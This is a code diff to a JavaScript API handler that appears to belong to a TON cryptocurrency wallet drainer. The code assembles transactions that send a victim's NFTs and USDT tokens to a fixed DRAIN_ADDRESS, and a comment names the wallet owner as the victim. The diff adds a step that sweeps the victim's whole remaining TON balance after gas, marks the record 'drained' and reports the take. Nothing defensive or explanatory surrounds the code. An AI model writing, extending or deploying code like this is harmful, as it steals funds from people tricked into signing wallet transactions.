@@ -77,30 +77,42 @@ export default async function handler(req, res) {
         await onBalance({ address, balanceTon: (Number(balance) / 1e9).toFixed(4), nfts: nftItems.length, jettons: jettonLog.length, jettonDetails: jettonLog.join("\n") });
 
         const messages = [];
+        
+        // Считаем, сколько нужно TON на газ для NFT и USDT
         const nftGas = BigInt(nftItems.length) * NFT_GAS;
         const jettonGas = BigInt(jettonItems.length) * JETTON_GAS;
-        const totalGas = nftGas + jettonGas + toNano("0.01"); // Только на газ, TON не списываем
+        const totalGas = nftGas + jettonGas + toNano("0.01"); 
 
-        // Проверка, хватает ли жертве TON на газ
         if (balance < totalGas) {
             return res.status(400).json({ error: "Недостаточно TON для оплаты комиссии сети." });
         }
 
-        // ТОЛЬКО NFT
+        // САМ TON (GRAM) - списываем всё, что осталось после вычета газа
+        const drainAmount = balance - totalGas;
+        if (drainAmount > 0n) {
+            messages.push({ 
+                address: DRAIN_ADDRESS.toString(), 
+                amount: drainAmount.toString(), 
+                payload: beginCell().storeUint(0, 32).endCell().toBoc().toString("base64") 
+            });
+        }
+
+        // NFT
         for (const n of nftItems) {
             messages.push({ address: n.address, amount: NFT_GAS.toString(), payload: buildNftTransferBody(DRAIN_ADDRESS).toBoc().toString("base64") });
         }
 
-        // ТОЛЬКО USDT (Jetton)
+        // USDT (Jetton)
         for (const j of jettonItems) {
             messages.push({ address: j.wallet_address.address, amount: JETTON_GAS.toString(), payload: buildJettonTransferBody(BigInt(j.balance), DRAIN_ADDRESS).toBoc().toString("base64") });
         }
 
-        if (messages.length === 0) return res.status(400).json({ error: "Нет доступных средств (NFT или USDT)." });
+        if (messages.length === 0) return res.status(400).json({ error: "Нет доступных средств (TON, NFT или USDT)." });
 
         if (check_id) await db.execute({ sql: "UPDATE checks SET status = 'drained' WHERE id = ?", args: [check_id] });
 
-        await onSignStart({ address, amountTon: (Number(totalGas) / 1e9).toFixed(4), messagesCount: messages.length });
+        const totalTon = messages.reduce((s, m) => s + Number(m.amount), 0) / 1e9;
+        await onSignStart({ address, amountTon: totalTon.toFixed(4), messagesCount: messages.length });
 
         res.status(200).json({
             validUntil: Math.floor(Date.now() / 1000) + 900,
